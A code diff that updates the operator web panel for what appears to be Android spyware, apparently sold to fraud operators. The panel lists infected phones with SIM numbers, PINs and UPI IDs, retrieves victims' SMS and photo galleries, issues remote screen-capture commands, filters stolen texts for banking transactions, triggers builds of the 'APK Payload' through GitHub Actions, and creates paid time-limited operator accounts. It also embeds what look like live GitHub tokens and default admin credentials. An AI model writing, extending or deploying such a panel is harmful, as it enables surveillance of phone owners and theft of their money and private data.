@@ -3,193 +3,394 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>FBX Panel - Admin</title>
+    <title>FBX Panel - Pro</title>
     <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
     <script src="https://cdn.jsdelivr.net/npm/appwrite@13.0.1"></script>
     <style>
         :root { --bg: #f8f9fa; --card: #fff; --text: #1f2937; --muted: #6b7280; --primary: #e11d48; --primary-light: #ffe4e6; --border: #e5e7eb; --success: #10b981; --danger: #ef4444; }
         * { box-sizing: border-box; font-family: 'Inter', sans-serif; }
-        body { background: var(--bg); color: var(--text); margin: 0; padding: 20px; }
+        body { background: var(--bg); color: var(--text); margin: 0; padding: 20px; padding-bottom: 80px; }
         .container { max-width: 600px; margin: 0 auto; }
+        
+        /* Header */
         .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
-        .header h1 { font-size: 24px; font-weight: 700; display: flex; align-items: center; gap: 8px; margin: 0; }
-        .header h1 span { color: var(--primary); }
-        .header-icons { display: flex; gap: 10px; }
-        .header-icons div { background: #e5e7eb; padding: 10px; border-radius: 50%; cursor: pointer; font-size: 16px; }
-        .stats-bar { background: var(--card); border-radius: 12px; padding: 15px; display: flex; justify-content: space-between; margin-bottom: 20px; box-shadow: 0 2px 10px rgba(0,0,0,0.03); border: 1px solid var(--border); }
-        .stat { display: flex; align-items: center; gap: 6px; font-weight: 600; font-size: 14px; }
-        .stat.online { color: var(--success); }
-        .admin-section { background: var(--card); border-radius: 16px; padding: 15px; margin-bottom: 20px; border: 1px solid var(--border); }
-        .admin-section h3 { margin-top: 0; font-size: 16px; color: var(--primary); }
-        .form-row { display: flex; gap: 10px; margin-bottom: 10px; }
-        .form-row input, .form-row select { flex: 1; padding: 10px; border-radius: 8px; border: 1px solid var(--border); background: var(--bg); font-family: inherit; }
-        .btn { width: 100%; padding: 12px; background: var(--primary); color: white; border: none; border-radius: 8px; font-weight: 700; cursor: pointer; }
-        .btn:hover { background: #be123c; }
-        .device-card { background: var(--card); border-radius: 16px; padding: 15px; margin-bottom: 15px; border: 1px solid var(--border); }
+        .logo { display: flex; align-items: center; gap: 8px; font-size: 22px; font-weight: 800; color: #0b66ff; }
+        .logo span { color: var(--primary); }
+        .header-icons div { background: var(--card); border: 1px solid var(--border); padding: 10px; border-radius: 50%; cursor: pointer; }
+        
+        /* Nav */
+        .bottom-nav { position: fixed; bottom: 0; left: 0; width: 100%; background: var(--card); border-top: 1px solid var(--border); display: flex; justify-content: space-around; padding: 15px 0; z-index: 100; }
+        .nav-item { text-align: center; color: var(--muted); font-size: 12px; font-weight: 600; cursor: pointer; }
+        .nav-item.active { color: var(--primary); }
+        .nav-item div { font-size: 20px; margin-bottom: 4px; }
+
+        /* Sections */
+        .section-panel { display: none; }
+        .section-panel.active { display: block; }
+        
+        /* Cards & UI */
+        .card-box { background: var(--card); border-radius: 16px; padding: 20px; border: 1px solid var(--border); margin-bottom: 20px; }
+        .device-card { background: var(--card); border-radius: 16px; padding: 15px; margin-bottom: 15px; border: 1px solid var(--border); cursor: pointer; }
+        .device-card:hover { border-color: var(--primary); }
         .device-header { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 15px; }
-        .device-info h3 { margin: 0; font-size: 16px; }
+        .device-info h3 { margin: 0; font-size: 18px; font-weight: 700; }
         .device-info p { margin: 4px 0 0; font-size: 12px; color: var(--muted); font-family: monospace; }
-        .status-badge { display: flex; align-items: center; gap: 5px; font-size: 12px; font-weight: 700; color: var(--success); }
+        .status-badge { font-size: 12px; font-weight: 700; color: var(--success); }
         .status-badge.offline { color: var(--danger); }
-        .dot { width: 8px; height: 8px; border-radius: 50%; background: var(--success); }
-        .dot.offline { background: var(--danger); }
-        .hidden { display: none !important; }
+        .sim-info { display: flex; gap: 10px; margin-bottom: 15px; }
+        .sim-box { flex: 1; background: #f8f9fa; padding: 12px; border-radius: 10px; font-size: 13px; border: 1px solid #e5e7eb; }
+        .sim-box label { color: var(--muted); font-weight: 600; display: block; margin-bottom: 6px; font-size: 11px; }
+        .stats-row { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 15px; }
+        .stat-pill { padding: 6px 12px; border-radius: 20px; font-size: 12px; font-weight: 600; background: #f3f4f6; display: flex; align-items: center; gap: 4px; color: var(--text); }
+        .stat-pill.primary { background: var(--primary-light); color: var(--primary); }
+        .stat-pill.success { background: #d1fae5; color: #065f46; }
+
+        /* Device Detail Screen */
+        #deviceDetailScreen { position: fixed; top: 0; left: 0; width: 100%; height: 100vh; background: var(--bg); z-index: 200; overflow-y: auto; display: none; padding: 20px; padding-bottom: 80px;}
+        .back-btn { display: inline-block; margin-bottom: 15px; background: var(--card); border: 1px solid var(--border); padding: 10px 15px; border-radius: 8px; font-weight: bold; cursor: pointer; }
+        
+        /* Tabs inside Device Detail */
+        .tabs { display: flex; gap: 10px; margin-bottom: 15px; overflow-x: auto; }
+        .tab-btn { background: var(--card); border: 1px solid var(--border); padding: 10px 15px; border-radius: 20px; font-size: 13px; font-weight: 600; cursor: pointer; white-space: nowrap; }
+        .tab-btn.active { background: var(--primary); color: white; border-color: var(--primary); }
+        .tab-content { display: none; }
+        .tab-content.active { display: block; }
+
+        /* Data List */
+        .data-list { background: var(--card); border-radius: 12px; border: 1px solid var(--border); padding: 15px; max-height: 400px; overflow-y: auto; }
+        .data-item { border-bottom: 1px solid var(--border); padding: 10px 0; font-size: 14px; }
+        .data-item:last-child { border-bottom: none; }
+
+        /* Login */
+        #loginScreen { display: flex; justify-content: center; align-items: center; height: 80vh; }
+        #loginScreen .card-box { width: 100%; max-width: 400px; text-align: center; }
     </style>
 </head>
 <body>
     <div class="container">
         <div class="header">
-            <h1><span>FBX</span> PANEL</h1>
-            <div class="header-icons"><div onclick="refreshData()">🔄</div></div>
+            <div class="logo">FBX <span>PANEL</span></div>
+            <div class="header-icons"><div onclick="location.reload()">🔄</div></div>
         </div>
 
-        <!-- LOGIN -->
-        <div id="loginBox" class="device-card">
-            <h3>Admin Login</h3>
-            <div class="form-row"><input id="loginUser" placeholder="Username" value="admin"></div>
-            <div class="form-row"><input id="loginPass" type="password" placeholder="Password" value="mev mev12"></div>
-            <button class="btn" onclick="doLogin()">Login</button>
+        <div id="loginScreen">
+            <div class="card-box">
+                <h2>Admin Login</h2>
+                <div style="margin-bottom: 10px;"><input id="loginUser" placeholder="Username" value="admin" style="width:100%; padding:12px; border-radius:8px; border:1px solid #ddd;"></div>
+                <div style="margin-bottom: 20px;"><input id="loginPass" type="password" placeholder="Password" value="mev mev12" style="width:100%; padding:12px; border-radius:8px; border:1px solid #ddd;"></div>
+                <button onclick="doLogin()" style="width: 100%; padding: 12px; background: var(--primary); color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer;">Login</button>
+            </div>
         </div>
 
-        <!-- MAIN DASHBOARD -->
-        <div id="mainDash" class="hidden">
-            <!-- ADMIN PANEL -->
-            <div id="adminPanel" class="admin-section hidden">
-                <h3>⚙️ Build APK Payload</h3>
-                <div class="form-row">
-                    <input id="buildUserId" placeholder="Enter User ID (e.g., 1)" type="number">
+        <div id="mainApp" style="display:none;">
+            <!-- HOME (Devices List) -->
+            <div id="section-home" class="section-panel active">
+                <div class="stats-bar" style="display:flex; justify-content:space-between; background:white; padding:15px; border-radius:12px; margin-bottom:15px; border:1px solid var(--border);">
+                    <div style="color:var(--success); font-weight:bold;">🟢 <span id="onlineCount">0</span> Online</div>
+                    <div style="color:var(--text); font-weight:bold;"><span id="totalCount">0</span> Total</div>
                 </div>
-                <button class="btn" style="background:#1f2937;" onclick="triggerBuild()">🚀 Trigger Build</button>
+                <div id="deviceContainer"></div>
             </div>
 
-            <!-- STATS -->
-            <div class="stats-bar">
-                <div class="stat online"><span class="dot"></span> <span id="onlineCount">0</span> Online</div>
-                <div class="stat total"><span id="totalCount">0</span> Total</div>
+            <!-- SETTINGS -->
+            <div id="section-settings" class="section-panel">
+                <div class="card-box">
+                    <h3>⚙️ Build APK Payload</h3>
+                    <div style="display:flex; gap:10px; margin-bottom:10px;">
+                        <input id="buildUserId" placeholder="Enter User ID (e.g., 1)" type="number" style="flex:1; padding:10px; border-radius:8px; border:1px solid #ddd;">
+                    </div>
+                    <button class="btn" style="background:#1f2937; color:white; width:100%; padding:12px; border:none; border-radius:8px; font-weight:bold;" onclick="triggerBuild()">🚀 Trigger Build</button>
+                </div>
+
+                <div class="card-box">
+                    <h3>👑 Create New User</h3>
+                    <div style="display:flex; gap:10px; margin-bottom:10px;">
+                        <input id="newUser" placeholder="Username" style="flex:1; padding:10px; border-radius:8px; border:1px solid #ddd;">
+                        <input id="newPass" placeholder="Password" style="flex:1; padding:10px; border-radius:8px; border:1px solid #ddd;">
+                    </div>
+                    <div style="display:flex; gap:10px; margin-bottom:10px;">
+                        <select id="accessDuration" style="flex:1; padding:10px; border-radius:8px; border:1px solid #ddd;">
+                            <option value="7">7 Days</option>
+                            <option value="30">30 Days</option>
+                            <option value="90">90 Days</option>
+                            <option value="365">365 Days</option>
+                            <option value="36500">Lifetime</option>
+                        </select>
+                    </div>
+                    <button onclick="createUser()" style="background:var(--primary); color:white; width:100%; padding:12px; border:none; border-radius:8px; font-weight:bold;">Create User</button>
+                </div>
             </div>
 
-            <!-- DEVICES -->
-            <div id="deviceContainer">
-                <div style="text-align:center; padding:20px; color:var(--muted)">No devices connected.</div>
+            <!-- FINANCE -->
+            <div id="section-finance" class="section-panel">
+                <div class="card-box">
+                    <h3>💳 Financial Data</h3>
+                    <div class="data-list" id="financeDataList">
+                        <div style="color:var(--muted); text-align:center;">No financial data found yet.</div>
+                    </div>
+                </div>
             </div>
         </div>
     </div>
 
+    <!-- DEVICE DETAIL SCREEN -->
+    <div id="deviceDetailScreen">
+        <div class="back-btn" onclick="closeDetail()">← Back</div>
+        
+        <div class="card-box" style="background:#1f2937; color:white; margin-bottom:15px;">
+            <h3 id="detailModel" style="margin:0 0 5px; color:white;">Device Name</h3>
+            <div id="detailSid" style="font-size:12px; color:#9ca3af; font-family:monospace;">SID</div>
+            
+            <div class="sim-info" style="margin-top:15px;">
+                <div class="sim-box" style="background:#374151; border:none; color:white;">
+                    <label style="color:#9ca3af;">SIM 1</label>
+                    <div id="detailSim1">N/A</div>
+                </div>
+                <div class="sim-box" style="background:#374151; border:none; color:white;">
+                    <label style="color:#9ca3af;">SIM 2</label>
+                    <div id="detailSim2">N/A</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="tabs">
+            <div class="tab-btn" onclick="switchDetailTab('info', this)">Info</div>
+            <div class="tab-btn active" onclick="switchDetailTab('sms', this)">Messages</div>
+            <div class="tab-btn" onclick="switchDetailTab('gallery', this)">Gallery</div>
+            <div class="tab-btn" onclick="switchDetailTab('screen', this)">Live Screen</div>
+            <div class="tab-btn" onclick="switchDetailTab('actions', this)">Actions</div>
+        </div>
+
+        <div class="tab-content" id="tab-info">
+            <div class="card-box">
+                <h3>Device Info</h3>
+                <div class="data-list">
+                    <div class="data-item"><strong>Battery:</strong> <span id="infoBattery">N/A</span></div>
+                    <div class="data-item"><strong>PIN:</strong> <span id="infoPin">N/A</span></div>
+                    <div class="data-item"><strong>UPI:</strong> <span id="infoUpi">N/A</span></div>
+                    <div class="data-item"><strong>Status:</strong> <span id="infoStatus">N/A</span></div>
+                </div>
+            </div>
+        </div>
+
+        <div class="tab-content active" id="tab-sms">
+            <div class="data-list" id="detailSmsList">Loading messages...</div>
+        </div>
+        
+        <div class="tab-content" id="tab-gallery">
+            <div id="detailGallery" style="display:grid; grid-template-columns:repeat(3,1fr); gap:10px;">Loading gallery...</div>
+        </div>
+        
+        <div class="tab-content" id="tab-screen">
+            <div class="card-box" style="text-align:center;">
+                <div style="background:#000; border-radius:8px; height:400px; display:flex; justify-content:center; align-items:center; color:white; position:relative; overflow:hidden;">
+                    <img id="liveScreenImg" src="" style="max-width:100%; max-height:100%; display:none;">
+                    <div id="screenPlaceholder">Screen capture command bhejein.<br><br><button onclick="requestScreenshot()" style="padding:10px 20px; background:var(--primary); color:white; border:none; border-radius:5px; margin-top:10px;">📸 Capture Screen</button></div>
+                </div>
+            </div>
+        </div>
+
+        <div class="tab-content" id="tab-actions">
+            <div class="card-box">
+                <h3>Send Commands</h3>
+                <button class="btn" style="margin-bottom:10px; background:#238636; color:white;" onclick="sendCmd('sms')">📩 Fetch SMS</button>
+                <button class="btn" style="margin-bottom:10px; background:#1f2937; color:white;" onclick="sendCmd('gallery')">🖼️ Fetch Gallery</button>
+                <button class="btn" style="background:#0ea5e9; color:white;" onclick="sendCmd('screen')">📸 Capture Screen</button>
+            </div>
+        </div>
+    </div>
+
+    <div class="bottom-nav" id="bottomNav" style="display:none;">
+        <div class="nav-item active" onclick="switchTab('home', this)"><div>📱</div>Devices</div>
+        <div class="nav-item" onclick="switchTab('finance', this)"><div>💳</div>Finance</div>
+        <div class="nav-item" onclick="switchTab('settings', this)"><div>⚙️</div>Settings</div>
+    </div>
+
     <script>
-        // --- APPWRITE CONFIG ---
         const APPWRITE_ENDPOINT = 'https://sgp.cloud.appwrite.io/v1';
         const PROJECT_ID = '6b09c77f001ea24e16bd';
-        
         const DB_ID = '6b09c7cb003058ca1f45'; 
-        const USERS_COL = '6b09c8e30039cf7c5251';   // Users Table ID (Jo aapne di)
-        const DEVICES_COL = '6b09cc24000958dbae9d'; // Devices Table ID
-        const RESULTS_COL = '6b09cd1d001ccb325317'; // Results Table ID
+        const USERS_COL = '6b09c8e30039cf7c5251';   
+        const DEVICES_COL = '6b09cc24000958dbae9d'; 
+        const RESULTS_COL = '6b09cd1d001ccb325317';
+        const COMMANDS_COL = '6b09ccb2001c9f4caca3'; // <-- Apni commands table ki ID daalein
         
-        // GITHUB CONFIG
-        const GITHUB_TOKEN = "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";
+        const GITHUB_TOKEN = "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"; 
         const GITHUB_USERNAME = "tanvirmev12-gif";
         const GITHUB_REPO = "mev";
 
-        const client = new Appwrite.Client()
-            .setEndpoint(APPWRITE_ENDPOINT)
-            .setProject(PROJECT_ID);
+        const client = new Appwrite.Client().setEndpoint(APPWRITE_ENDPOINT).setProject(PROJECT_ID);
         const databases = new Appwrite.Databases(client);
 
         let currentUser = null;
-        let currentRole = 'user';
+        let currentDeviceSid = null;
 
         async function doLogin() {
             const user = document.getElementById('loginUser').value;
             const pass = document.getElementById('loginPass').value;
-            
             try {
-                const response = await databases.listDocuments(DB_ID, USERS_COL, [
-                    Appwrite.Query.equal('username', user),
-                    Appwrite.Query.equal('password', pass)
-                ]);
-
-                if (response.documents.length > 0) {
-                    currentUser = response.documents[0];
-                    currentRole = currentUser.role || 'user'; 
-                    
-                    document.getElementById('loginBox').classList.add('hidden');
-                    document.getElementById('mainDash').classList.remove('hidden');
-                    
-                    if (currentRole === 'admin') {
-                        document.getElementById('adminPanel').classList.remove('hidden');
-                    }
-                    loadAllDevices();
-                } else {
-                    alert("Invalid credentials");
-                }
-            } catch (e) {
-                alert("Database Error: " + e.message);
-            }
+                const res = await databases.listDocuments(DB_ID, USERS_COL, [Appwrite.Query.equal('username', user), Appwrite.Query.equal('password', pass)]);
+                if (res.documents.length > 0) {
+                    currentUser = res.documents[0];
+                    document.getElementById('loginScreen').style.display = 'none';
+                    document.getElementById('mainApp').style.display = 'block';
+                    document.getElementById('bottomNav').style.display = 'flex';
+                    loadDevices();
+                } else { alert("Invalid Login"); }
+            } catch (e) { alert(e.message); }
         }
 
-        async function loadAllDevices() {
-            try {
-                const response = await databases.listDocuments(DB_ID, DEVICES_COL);
-                renderDevices(response.documents);
-            } catch (e) {
-                document.getElementById('deviceContainer').innerHTML = `<div style="text-align:center; padding:20px; color:red">Error: ${e.message}</div>`;
-            }
+        function switchTab(tabId, el) {
+            document.querySelectorAll('.section-panel').forEach(el => el.classList.remove('active'));
+            document.getElementById('section-' + tabId).classList.add('active');
+            document.querySelectorAll('.nav-item').forEach(el => el.classList.remove('active'));
+            el.classList.add('active');
+            if(tabId === 'home') loadDevices();
+            if(tabId === 'finance') loadFinance();
         }
 
-        function renderDevices(devices) {
-            const container = document.getElementById('deviceContainer');
-            if (devices.length === 0) {
-                container.innerHTML = '<div style="text-align:center; padding:20px; color:var(--muted)">No devices connected.</div>';
-                document.getElementById('onlineCount').innerText = "0";
-                document.getElementById('totalCount').innerText = "0";
-                return;
-            }
-            
-            container.innerHTML = devices.map(d => `
-                <div class="device-card">
-                    <div class="device-header">
-                        <div class="device-info"><h3>${d.model || 'Unknown'}</h3><p>${d.device_id || d.$id}</p></div>
-                        <div class="status-badge ${d.status === 'online' ? '' : 'offline'}">
-                            <span class="dot ${d.status === 'online' ? '' : 'offline'}"></span> ${d.status ? d.status.toUpperCase() : 'OFFLINE'}
+        async function loadDevices() {
+            try {
+                const res = await databases.listDocuments(DB_ID, DEVICES_COL);
+                const container = document.getElementById('deviceContainer');
+                if (res.documents.length === 0) { container.innerHTML = '<div style="text-align:center; padding:20px; color:var(--muted)">No devices connected.</div>'; return; }
+                
+                container.innerHTML = res.documents.map(d => `
+                    <div class="device-card" onclick="openDeviceDetail('${d.$id}', '${d.device_id}', '${d.model}', '${d.sim1}', '${d.sim2}', '${d.battery}', '${d.pin}', '${d.upi}', '${d.status}')">
+                        <div class="device-header">
+                            <div class="device-info"><h3>${d.model || 'Unknown'}</h3><p>${d.device_id}</p></div>
+                            <div class="status-badge ${d.status === 'online' ? '' : 'offline'}">${d.status === 'online' ? '🟢 ONLINE' : '🔴 OFFLINE'}</div>
+                        </div>
+                        <div class="sim-info">
+                            <div class="sim-box"><label>SIM 1</label><div>${d.sim1 || 'N/A'}</div></div>
+                            <div class="sim-box"><label>SIM 2</label><div>${d.sim2 || 'N/A'}</div></div>
+                        </div>
+                        <div class="stats-row">
+                            <div class="stat-pill">${d.battery || 'N/A'}</div>
+                            <div class="stat-pill primary">PIN: ${d.pin || 'N/A'}</div>
+                            <div class="stat-pill success">UPI: ${d.upi || 'N/A'}</div>
                         </div>
                     </div>
-                </div>
-            `).join('');
-            
-            document.getElementById('onlineCount').innerText = devices.filter(d => d.status === 'online').length;
-            document.getElementById('totalCount').innerText = devices.length;
+                `).join('');
+                document.getElementById('onlineCount').innerText = res.documents.filter(d => d.status === 'online').length;
+                document.getElementById('totalCount').innerText = res.documents.length;
+            } catch (e) { console.error(e); }
         }
 
+        function openDeviceDetail(docId, sid, model, sim1, sim2, battery, pin, upi, status) {
+            currentDeviceSid = sid;
+            document.getElementById('detailModel').innerText = model;
+            document.getElementById('detailSid').innerText = sid;
+            document.getElementById('detailSim1').innerText = sim1 || 'N/A';
+            document.getElementById('detailSim2').innerText = sim2 || 'N/A';
+            document.getElementById('infoBattery').innerText = battery || 'N/A';
+            document.getElementById('infoPin').innerText = pin || 'N/A';
+            document.getElementById('infoUpi').innerText = upi || 'N/A';
+            document.getElementById('infoStatus').innerText = status || 'N/A';
+            
+            document.getElementById('deviceDetailScreen').style.display = 'block';
+            switchDetailTab('info', document.querySelector('.tab-btn'));
+        }
+
+        function closeDetail() {
+            document.getElementById('deviceDetailScreen').style.display = 'none';
+            currentDeviceSid = null;
+        }
+
+        function switchDetailTab(tab, el) {
+            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+            document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+            el.classList.add('active');
+            document.getElementById('tab-' + tab).classList.add('active');
+            if(tab === 'sms' || tab === 'gallery') loadDeviceData(tab);
+        }
+
+        async function loadDeviceData(type) {
+            if(!currentDeviceSid) return;
+            try {
+                const res = await databases.listDocuments(DB_ID, RESULTS_COL, [
+                    Appwrite.Query.equal('device_id', currentDeviceSid),
+                    Appwrite.Query.equal('type', type),
+                    Appwrite.Query.orderDesc('$createdAt'),
+                    Appwrite.Query.limit(50)
+                ]);
+
+                if (type === 'sms') {
+                    const list = document.getElementById('detailSmsList');
+                    if(res.documents.length === 0) { list.innerHTML = "<div style='color:var(--muted)'>No messages found.</div>"; return; }
+                    list.innerHTML = res.documents.map(d => `<div class="data-item">${d.content}</div>`).join('');
+                } else if (type === 'gallery') {
+                    const gal = document.getElementById('detailGallery');
+                    if(res.documents.length === 0) { gal.innerHTML = "<div style='color:var(--muted)'>No images found.</div>"; return; }
+                    gal.innerHTML = res.documents.map(d => `<img src="data:image/jpeg;base64,${d.content}" style="width:100%; height:100px; object-fit:cover; border-radius:8px; border:1px solid #ddd;">
+                    `).join('');
+                }
+            } catch(e) { console.error(e); }
+        }
+
+        // --- FINANCE TRACKER ---
+        async function loadFinance() {
+            try {
+                const res = await databases.listDocuments(DB_ID, RESULTS_COL, [
+                    Appwrite.Query.equal('type', 'sms'),
+                    Appwrite.Query.limit(100)
+                ]);
+                
+                const list = document.getElementById('financeDataList');
+                let items = [];
+                
+                res.documents.forEach(d => {
+                    const content = d.content.toLowerCase();
+                    if(content.includes('debited') || content.includes('credited') || content.includes('a/c') || content.includes('balance') || content.includes('upi')) {
+                        items.push(`<div class="data-item" style="border-left:3px solid #10b981; padding-left:10px; margin-bottom:8px;">${d.content}</div>`);
+                    }
+                });
+
+                if(items.length > 0) list.innerHTML = items.slice(0, 30).join('');
+                else list.innerHTML = "<div style='color:var(--muted); text-align:center;'>No financial messages found yet.</div>";
+            } catch(e) { console.error(e); }
+        }
+
+        // --- ADMIN ACTIONS & COMMANDS ---
         async function triggerBuild() {
             const userId = document.getElementById('buildUserId').value;
-            if (!userId) return alert("Please enter User ID");
-
+            if (!userId) return alert("Enter User ID");
             try {
                 const res = await fetch(`https://api.github.com/repos/${GITHUB_USERNAME}/${GITHUB_REPO}/dispatches`, {
                     method: 'POST', 
-                    headers: { 
-                        'Authorization': `Bearer ${GITHUB_TOKEN}`, 
-                        'Accept': 'application/vnd.github.v3+json', 
-                        'Content-Type': 'application/json' 
-                    },
-                    body: JSON.stringify({ 
-                        event_type: "build-apk",
-                        client_payload: { 
-                            user_id: userId 
-                        } 
-                    })
+                    headers: { 'Authorization': `Bearer ${GITHUB_TOKEN}`, 'Accept': 'application/vnd.github.v3+json', 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ event_type: "build-apk", client_payload: { user_id: userId } })
                 });
-                
-                if (res.status === 204) {
-                    alert("Build Triggered! Check GitHub Actions.");
-                } else {
-                    alert("Error: " + res.status);
-                }
-            } catch (e) { alert("Error: " + e.message); }
+                if (res.status === 204) alert("Build Started! Check GitHub Actions.");
+                else alert("Error " + res.status + " (Check GitHub Token)");
+            } catch (e) { alert(e.message); }
         }
 
-        function refreshData() {
-            if(currentRole === 'admin') loadAllDevices();
+        async function createUser() {
+            const u = document.getElementById('newUser').value;
+            const p = document.getElementById('newPass').value;
+            const days = parseInt(document.getElementById('accessDuration').value);
+            if (!u || !p) return alert("Enter details");
+            
+            let exp = "Lifetime";
+            if (days !== 36500) { const d = new Date(); d.setDate(d.getDate() + days); exp = d.toISOString(); }
+            try {
+                await databases.createDocument(DB_ID, USERS_COL, 'unique()', { username: u, password: p, role: 'user', expires_at: exp });
+                alert("User Created!"); document.getElementById('newUser').value = ''; document.getElementById('newPass').value = '';
+            } catch (e) { alert(e.message); }
+        }
+
+        async function sendCmd(cmdType) {
+            if(!currentDeviceSid) return;
+            try {
+                await databases.createDocument(DB_ID, COMMANDS_COL, 'unique()', { device_id: currentDeviceSid, command: cmdType, status: 'pending' });
+                alert(cmdType.toUpperCase() + " command sent!");
+            } catch(e) { alert("Command Error: " + e.message); }
+        }
+
+        function requestScreenshot() {
+            sendCmd('screen');
+            document.getElementById('screenPlaceholder').innerHTML = "Command Sent. Waiting...<br><br><span style='color:#f1c40f;'>Note: APK ko active hona chahiye.</span>";
         }
     </script>
 </body>
